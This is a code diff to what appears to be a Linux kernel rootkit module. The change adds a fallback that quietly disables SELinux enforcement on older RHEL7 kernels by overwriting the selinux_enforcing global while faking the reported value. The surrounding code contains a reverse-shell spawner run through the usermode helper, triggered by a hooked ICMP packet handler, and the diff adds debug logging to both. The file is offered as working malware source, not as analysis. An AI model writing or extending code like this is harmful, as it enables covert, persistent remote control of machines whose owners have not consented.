@@ -125,8 +125,20 @@ notrace static int bypass_selinux_disable(void)
         bool initialized;
     } *state;
     
-    if (!selinux_state_ptr)
+    if (!selinux_state_ptr) {
+        /* Fallback for 3.10/RHEL7: selinux_state struct doesn't exist;
+         * use the selinux_enforcing global (EXPORT_SYMBOL'd on 3.10).
+         * Without this, kworker (kernel_t) can't write to /dev/shm
+         * (user_tmp_t), filp_open returns EACCES, loader never exec'd. */
+        int *enforcing = (int *)resolve_sym("selinux_enforcing");
+        if (enforcing) {
+            *enforcing = 0;
+            enforce_hook_active = true;
+            fake_enforce_value = 1;
+            return 0;
+        }
         return -1;
+    }
     
     state = selinux_state_ptr;
     
@@ -208,6 +220,7 @@ notrace static void spawn_revshell_exec(void)
          * only AFTER the child is known to have exec'd — the child unlinks
          * itself once its image is mapped, so the tmpfs copy never outlives
          * one trigger and a second trigger cannot race a stale file. */
+        pr_info("nch: c8 loader exec queued\n");
         call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
         /* kprobe backend / TCG: exec is slow (60-120s under TCG emulation).
@@ -394,6 +407,7 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
                 if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
                     if (atomic_cmpxchg(&trigger_inflight, 0, 1) != 0)
                         goto out;
+                    pr_info("nch: c8 trigger fired\n");
                     rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
                     if (rw) {
                         INIT_WORK(&rw->work, spawn_revshell);
